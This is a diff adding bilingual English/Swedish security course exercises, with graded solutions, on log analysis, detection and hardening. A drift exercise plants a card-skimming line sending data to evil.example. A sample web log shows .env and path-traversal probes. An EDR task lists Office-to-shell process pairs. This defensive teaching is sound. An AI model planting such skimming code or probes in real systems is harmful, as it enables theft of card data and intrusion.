@@ -1,0 +1,306 @@
++++ Logs and traces ¦ Loggar och spår
+## what-to-log | What should be logged? ¦ Vad ska loggas?
+~~~sort Log | Never log ¦ Logga | Logga aldrig
+Who logged in, when and from where ¦ Vem som loggade in, när och varifrån = 1
+Failed attempts ¦ Misslyckade försök = 1
+Passwords, even wrong ones ¦ Lösenord, även felaktiga = 2
+Changes of permissions ¦ Ändrade behörigheter = 1
+Whole card numbers ¦ Hela kortnummer = 2
+~~~
+? Why not even wrong passwords? ¦ Varför inte ens felaktiga lösenord?
++ They are often almost right, or right for another site ¦ De är ofta nästan rätt, eller rätt för en annan webbplats
+- They take up space ¦ De tar plats
+= A log is read by many. ¦ En logg läses av många.
+## failed-logins | Count failures ¦ Räkna misslyckanden
+~~~sh Who is guessing passwords? ¦ Vem gissar lösenord?
+@file /var/log/auth.log
+Dec 28 03:10:01 srv sshd[811]: Failed password for root from 203.0.113.9 port 4001 ssh2
+Dec 28 03:10:03 srv sshd[812]: Failed password for admin from 203.0.113.9 port 4002 ssh2
+Dec 28 03:10:05 srv sshd[813]: Failed password for test from 203.0.113.9 port 4003 ssh2
+Dec 28 07:58:40 srv sshd[901]: Failed password for kim from 198.51.100.4 port 5120 ssh2
+Dec 28 07:58:52 srv sshd[902]: Accepted publickey for kim from 198.51.100.4 port 5121 ssh2
+@goal Show only the failed ones ¦ Visa bara de misslyckade :: out Failed password for root
+@goal Count per address, most first ¦ Räkna per adress, flest först :: out 3 203.0.113.9
+@goal Did that address succeed at any time? Search for `Accepted` ¦ Lyckades den adressen någon gång? Sök efter `Accepted` :: only Dec 28 07:58:52 srv sshd[902]: Accepted publickey for kim from 198.51.100.4 port 5121 ssh2
+@solution
+grep Failed /var/log/auth.log
+grep -o "from [0-9.]*" /var/log/auth.log | cut -d" " -f2 | sort | uniq -c | sort -rn
+grep Accepted /var/log/auth.log
+~~~
+? What is Kim's line at 07:58:40 most probably? ¦ Vad är Kims rad 07:58:40 troligen?
+- An attack ¦ Ett angrepp
++ A typing error ¦ Ett skrivfel
+= One failure and then success from the usual address. ¦ Ett misslyckande och sedan rätt från den vanliga adressen.
+## password-spraying | One password, many accounts ¦ Ett lösenord, många konton
+~~~py Find addresses that have failed against at least `limit` **different** users. Lines are (address, user, ok). ¦ Hitta adresser som har misslyckats mot minst `limit` **olika** användare. Rader är (adress, användare, ok).
+def spraying(lines, limit):
+    return []
+
+L = [("a", u, False) for u in ("kim", "robin", "sam", "alex")] + [("b", "kim", False)] * 9 + [("c", "kim", True)]
+print(spraying(L, 4))
+--- check
+EQ('spraying(L, 4)', ['a'])
+EQ('spraying(L, 1)', ['a', 'b'])
+--- solution
+def spraying(lines, limit):
+    users = {}
+    for address, user, ok in lines:
+        if not ok:
+            users.setdefault(address, set()).add(user)
+    return sorted(a for a, u in users.items() if len(u) >= limit)
+
+L = [("a", u, False) for u in ("kim", "robin", "sam", "alex")] + [("b", "kim", False)] * 9 + [("c", "kim", True)]
+print(spraying(L, 4))
+~~~
+? Why does locking after five errors not help here? ¦ Varför hjälper det inte att låsa efter fem fel här?
++ Each account only gets one or two attempts ¦ Varje konto får bara ett eller två försök
+- It does help ¦ Det hjälper visst
+= Look across accounts, not only at each one. ¦ Titta tvärs över konton, inte bara på ett i taget.
+## impossible-travel | Two places at once ¦ Två platser samtidigt
+~~~py Two logins as (hour, latitude, longitude). Return True if the speed needed is over 1 000 km/h. The distance function is ready. ¦ Två inloggningar som (timme, latitud, longitud). Returnera True om hastigheten som krävs är över 1 000 km/h. Avståndsfunktionen är klar.
+from math import radians, sin, cos, asin, sqrt
+
+def km(a, b, c, d):
+    a, b, c, d = map(radians, (a, b, c, d))
+    return 6371 * 2 * asin(sqrt(sin((c - a) / 2) ** 2 + cos(a) * cos(c) * sin((d - b) / 2) ** 2))
+
+def impossible(first, second):
+    return False
+
+print(impossible((8, 59.3, 18.1), (10, 40.7, -74.0)))
+--- check
+EQ('impossible((8, 59.3, 18.1), (10, 40.7, -74.0))', True)
+EQ('impossible((8, 59.3, 18.1), (10, 57.7, 12.0))', False)
+EQ('impossible((8, 59.3, 18.1), (8, 59.3, 18.1))', False)
+EQ('impossible((8, 59.3, 18.1), (8, 57.7, 12.0))', True)
+--- solution
+from math import radians, sin, cos, asin, sqrt
+
+def km(a, b, c, d):
+    a, b, c, d = map(radians, (a, b, c, d))
+    return 6371 * 2 * asin(sqrt(sin((c - a) / 2) ** 2 + cos(a) * cos(c) * sin((d - b) / 2) ** 2))
+
+def impossible(first, second):
+    way = km(*first[1:], *second[1:])
+    return way > 1000 * abs(second[0] - first[0])
+
+print(impossible((8, 59.3, 18.1), (10, 40.7, -74.0)))
+~~~
+? What is a common harmless cause? ¦ Vad är en vanlig ofarlig orsak?
+- Teleportation ¦ Teleportering
++ A VPN that comes out in another country ¦ Ett VPN som kommer ut i ett annat land
+= Ask the person before you lock the account, if there is time. ¦ Fråga personen innan du låser kontot, om det finns tid.
+## time-sync-for-evidence | The clocks must agree ¦ Klockorna måste stämma
+~~~py Merge logs from several machines in the right order. Each is (offset in seconds, [(time, text)…]), where offset is how much the clock is **fast**. Return a list of (right time, text). ¦ Slå ihop loggar från flera maskiner i rätt ordning. Varje är (fel i sekunder, [(tid, text)…]), där felet är hur mycket klockan går **före**. Returnera en lista med (rätt tid, text).
+def merge(logs):
+    return []
+
+print(merge([(120, [(1120, "firewall: in")]), (0, [(1005, "server: login")])]))
+--- check
+EQ('merge([(120, [(1120, "firewall: in")]), (0, [(1005, "server: login")])])', [(1000, 'firewall: in'), (1005, 'server: login')])
+EQ('merge([])', [])
+--- solution
+def merge(logs):
+    return sorted((t - off, text) for off, lines in logs for t, text in lines)
+
+print(merge([(120, [(1120, "firewall: in")]), (0, [(1005, "server: login")])]))
+~~~
+? In which time zone should logs be written? ¦ I vilken tidszon ska loggar skrivas?
++ UTC everywhere ¦ UTC överallt
+- Each country's own ¦ Varje lands egen
+= Then the night when the clock is changed is not a problem either. ¦ Då är inte heller natten när klockan ställs om ett problem.
+## protect-the-logs | Logs that cannot be changed ¦ Loggar som inte går att ändra
+~~~py Chain the lines: each hash is sha256 of (previous hash + text). `chain(lines)` returns the hashes, `broken(lines, hashes)` returns the index of the first line that does not agree, or `None`. Begin with an empty string. ¦ Kedja raderna: varje hash är sha256 av (förra hashen + text). `chain(lines)` returnerar hasharna, `broken(lines, hashes)` returnerar index för första raden som inte stämmer, eller `None`. Börja med en tom sträng.
+import hashlib
+
+def chain(lines):
+    return [hashlib.sha256(t.encode()).hexdigest() for t in lines]
+
+def broken(lines, hashes):
+    return None
+
+L = ["login kim", "delete file", "logout kim"]
+H = chain(L)
+print(broken(["login kim", "read file", "logout kim"], H))
+--- check
+L = ['a', 'b', 'c']; H = chain(L)
+assert H[1] == hashlib.sha256((H[0] + 'b').encode()).hexdigest(), 'Each hash should include the previous one'
+assert broken(L, H) is None and broken(['a', 'x', 'c'], H) == 1
+--- solution
+import hashlib
+
+def chain(lines):
+    out, last = [], ""
+    for t in lines:
+        last = hashlib.sha256((last + t).encode()).hexdigest()
+        out.append(last)
+    return out
+
+def broken(lines, hashes):
+    return next((i for i, (a, b) in enumerate(zip(chain(lines), hashes)) if a != b), None)
+
+L = ["login kim", "delete file", "logout kim"]
+H = chain(L)
+print(broken(["login kim", "read file", "logout kim"], H))
+~~~
+? The intruder calculates all the hashes again. What saves you? ¦ Inkräktaren räknar om alla hashar. Vad räddar dig?
+- Nothing ¦ Inget
++ That the latest hash is also saved somewhere else ¦ Att den senaste hashen också sparas någon annanstans
+= Send the logs away at once to a server the machine cannot delete on. ¦ Skicka iväg loggarna direkt till en server som maskinen inte kan radera på.
+## read-web-attacks | Attacks in the web log ¦ Angrepp i webbloggen
+~~~sh Sort out what has happened. ¦ Red ut vad som har hänt.
+@file /var/log/nginx/access.log
+198.51.100.4 "GET / HTTP/1.1" 200
+203.0.113.9 "GET /wp-login.php HTTP/1.1" 404
+203.0.113.9 "GET /.env HTTP/1.1" 200
+203.0.113.9 "GET /../../etc/passwd HTTP/1.1" 400
+198.51.100.4 "GET /contact HTTP/1.1" 200
+@goal Show everything from 203.0.113.9 ¦ Visa allt från 203.0.113.9 :: out wp-login
+@goal Which of its calls **succeeded** (200)? Show only that line ¦ Vilket av dess anrop **lyckades** (200)? Visa bara den raden :: only 203.0.113.9 "GET /.env HTTP/1.1" 200
+@solution
+grep 203.0.113.9 /var/log/nginx/access.log
+grep 203.0.113.9 /var/log/nginx/access.log | grep " 200"
+~~~
+? What do you do now? ¦ Vad gör du nu?
++ Block `.env`, and change **all** passwords and keys that were in it ¦ Stoppar `.env`, och byter **alla** lösenord och nycklar som fanns i den
+- Block the address and go home ¦ Blockerar adressen och går hem
+= The 404 lines are noise. The 200 line is an incident. ¦ 404-raderna är brus. 200-raden är en incident.
++++ Harden systems ¦ Härda system
+## harden-linux-checklist | Fewer doors ¦ Färre dörrar
+~~~sh Tighten SSH. ¦ Skärp SSH.
+@rootcmd systemctl reload sshd?
+@file /etc/ssh/sshd_config
+Port 22
+PermitRootLogin yes
+PasswordAuthentication yes
+@goal `PermitRootLogin` should be `no` ¦ `PermitRootLogin` ska vara `no` :: has /etc/ssh/sshd_config PermitRootLogin no
+@goal `PasswordAuthentication` should be `no` ¦ `PasswordAuthentication` ska vara `no` :: has /etc/ssh/sshd_config PasswordAuthentication no
+@goal Reload the service: `sudo systemctl reload sshd` ¦ Ladda om tjänsten: `sudo systemctl reload sshd` :: ran systemctl reload sshd
+@solution
+sudo sed -i "s/PermitRootLogin yes/PermitRootLogin no/" /etc/ssh/sshd_config
+sudo sed -i "s/PasswordAuthentication yes/PasswordAuthentication no/" /etc/ssh/sshd_config
+sudo systemctl reload sshd
+~~~
+? What must you do **before** passwords are turned off? ¦ Vad måste du göra **innan** lösenord stängs av?
+- Restart ¦ Starta om
++ Test that you get in with a key, and keep the old window open ¦ Prova att du kommer in med nyckel, och ha det gamla fönstret öppet
+= The old window is your ladder. ¦ Det gamla fönstret är din stege.
+## harden-windows | Windows: the important switches ¦ Windows: de viktiga reglagen
+~~~sort Turn on | Turn off ¦ Slå på | Stäng av
+BitLocker = 1
+SMBv1 = 2
+Defender with tamper protection ¦ Defender med manipulationsskydd = 1
+Macros in files from the internet ¦ Makron i filer från internet = 2
+Unique local administrator password per computer (LAPS) ¦ Unikt lokalt administratörslösenord per dator (LAPS) = 1
+~~~
+? All computers have the same local administrator password. What happens at an intrusion? ¦ Alla datorer har samma lokala administratörslösenord. Vad händer vid ett intrång?
++ Whoever takes one computer takes them all ¦ Den som tar en dator tar alla
+- Nothing special ¦ Inget särskilt
+= LAPS changes the password automatically and saves it safely. ¦ LAPS byter lösenordet automatiskt och sparar det säkert.
+## least-privilege-practice | Only what is needed ¦ Bara det som behövs
+~~~py `too_much(given, used)`: permissions given but never used, per user, sorted. Leave out users with nothing superfluous. ¦ `too_much(given, used)`: behörigheter som getts men aldrig använts, per användare, sorterade. Utelämna användare utan överflöd.
+def too_much(given, used):
+    return given
+
+G = {"kim": ["read", "write", "admin"], "robin": ["read"]}
+U = {"kim": ["read", "write"], "robin": ["read"]}
+print(too_much(G, U))
+--- check
+EQ('too_much(G, U)', {'kim': ['admin']})
+EQ('too_much({"a": ["x", "b"]}, {})', {'a': ['b', 'x']})
+--- solution
+def too_much(given, used):
+    extra = {u: sorted(set(g) - set(used.get(u, []))) for u, g in given.items()}
+    return {u: e for u, e in extra.items() if e}
+
+G = {"kim": ["read", "write", "admin"], "robin": ["read"]}
+U = {"kim": ["read", "write"], "robin": ["read"]}
+print(too_much(G, U))
+~~~
+? A permission has not been used for 90 days. Remove it at once? ¦ En behörighet har inte använts på 90 dagar. Ta bort den direkt?
+- Always ¦ Alltid
++ Ask first: some things are done once a year, such as the annual accounts ¦ Fråga först: vissa saker görs en gång per år, till exempel bokslutet
+= And make it easy to get it back for a day. ¦ Och gör det lätt att få tillbaka den för en dag.
+## application-allowlisting | Only known programs ¦ Bara kända program
+~~~sort Allow list suits | Allow list is difficult ¦ Tillåtlista passar | Tillåtlista är svårt
+The till in the shop ¦ Kassan i butiken = 1
+The operator's panel computer ¦ Operatörens paneldator = 1
+The developer who builds new programs all day ¦ Utvecklaren som bygger nya program hela dagen = 2
+~~~
+~~~order Introduce it. ¦ Inför den.
+Run in listening mode, only log ¦ Kör i lyssnarläge, bara logga
+Collect what is really used ¦ Samla vad som verkligen används
+Allow by signature, not by file name ¦ Tillåt efter signatur, inte efter filnamn
+Test on ten computers ¦ Prova på tio datorer
+Turn on for everybody, with a quick way to ask for exceptions ¦ Slå på för alla, med en snabb väg för undantag
+~~~
+? Why not allow by file name? ¦ Varför inte tillåta efter filnamn?
++ Malware can be called `calc.exe` ¦ Skadlig kod kan heta `calc.exe`
+- Names are too long ¦ Namn är för långa
+= A signature or a hash is harder to forge. ¦ En signatur eller hash är svårare att förfalska.
+## baseline-and-drift | Known good state ¦ Känt bra läge
+~~~sh Compare the site with a known good copy. ¦ Jämför webbplatsen med en känd, bra kopia.
+@file /srv/web/index.html
+<h1>Welcome</h1>
+@file /srv/web/pay.js
+send("https://shop.example/pay")
+send("https://evil.example/copy")
+@file /srv/baseline/pay.js
+send("https://shop.example/pay")
+@file /srv/baseline/index.html
+<h1>Welcome</h1>
+@goal Compare `pay.js` in the two folders and save the difference: `diff /srv/baseline/pay.js /srv/web/pay.js > seen.txt` ¦ Jämför `pay.js` i de två mapparna och spara skillnaden: `diff /srv/baseline/pay.js /srv/web/pay.js > seen.txt` :: has /home/student/seen.txt evil.example
+@goal Restore `pay.js` from the baseline ¦ Återställ `pay.js` från grundversionen :: lacks /srv/web/pay.js evil.example
+@solution
+diff /srv/baseline/pay.js /srv/web/pay.js > seen.txt
+sudo cp /srv/baseline/pay.js /srv/web/pay.js
+~~~
+? The file is restored. Finished? ¦ Filen är återställd. Klart?
+- Yes ¦ Ja
++ No, find how it was changed, otherwise it happens again ¦ Nej, ta reda på hur den ändrades, annars händer det igen
+= And customers' cards may have been copied: it is an incident. ¦ Och kunders kort kan ha kopierats: det är en incident.
+## antivirus-and-edr | From list to behaviour ¦ Från lista till beteende
+~~~sort Antivirus by list | EDR by behaviour ¦ Antivirus med lista | EDR efter beteende
+Recognises a known file ¦ Känner igen en känd fil = 1
+Word starts PowerShell, which fetches a file ¦ Word startar PowerShell, som hämtar en fil = 2
+Can isolate the computer from the network ¦ Kan isolera datorn från nätverket = 2
+~~~
+~~~py Mark suspicious pairs (parent, child): an Office program that starts a command tool. ¦ Markera misstänkta par (förälder, barn): ett Office-program som startar ett kommandoverktyg.
+OFFICE = {"winword.exe", "excel.exe", "outlook.exe"}
+SHELL = {"powershell.exe", "cmd.exe", "wscript.exe"}
+
+def suspicious(events):
+    return []
+
+E = [("explorer.exe", "winword.exe"), ("WINWORD.EXE", "powershell.exe"), ("explorer.exe", "cmd.exe")]
+print(suspicious(E))
+--- check
+EQ('suspicious(E)', [('WINWORD.EXE', 'powershell.exe')])
+--- solution
+OFFICE = {"winword.exe", "excel.exe", "outlook.exe"}
+SHELL = {"powershell.exe", "cmd.exe", "wscript.exe"}
+
+def suspicious(events):
+    return [(p, c) for p, c in events if p.lower() in OFFICE and c.lower() in SHELL]
+
+E = [("explorer.exe", "winword.exe"), ("WINWORD.EXE", "powershell.exe"), ("explorer.exe", "cmd.exe")]
+print(suspicious(E))
+~~~
+? EDR alarms, but nobody looks at night. What is it worth? ¦ EDR larmar, men ingen tittar på natten. Vad är det värt?
++ Little: an alarm without a person is only a log ¦ Lite: ett larm utan människa är bara en logg
+- As much as ever ¦ Lika mycket
+= Buy monitoring, or let the program isolate automatically. ¦ Köp övervakning, eller låt programmet isolera automatiskt.
+## backup-against-ransomware | Backup that survives ¦ Backup som överlever
+~~~sort Survives | Is lost ¦ Överlever | Går förlorad
+Copy that cannot be changed for 30 days (immutable) ¦ Kopia som inte går att ändra på 30 dagar (immutable) = 1
+Shared folder that everybody can write to ¦ Delad mapp som alla kan skriva till = 2
+Tape in a safe ¦ Band i ett kassaskåp = 1
+Backup server with the same administrator account as the rest ¦ Backupserver med samma administratörskonto som resten = 2
+~~~
+~~~calc
+4 TB must be restored at 100 MB/s. How many hours (10⁶ MB per TB)? ¦ 4 TB ska återställas med 100 MB/s. Hur många timmar (10⁶ MB per TB)? = 11.1 ± 0.1 h
+~~~
+? The intruder had been in the network for 40 days. What does that mean for the backup? ¦ Inkräktaren hade varit i nätverket i 40 dagar. Vad betyder det för backupen?
+- Nothing ¦ Inget
++ Recent copies may contain the back door ¦ Färska kopior kan innehålla bakdörren
+= Restore data, but build the systems anew. ¦ Återställ data, men bygg systemen på nytt.
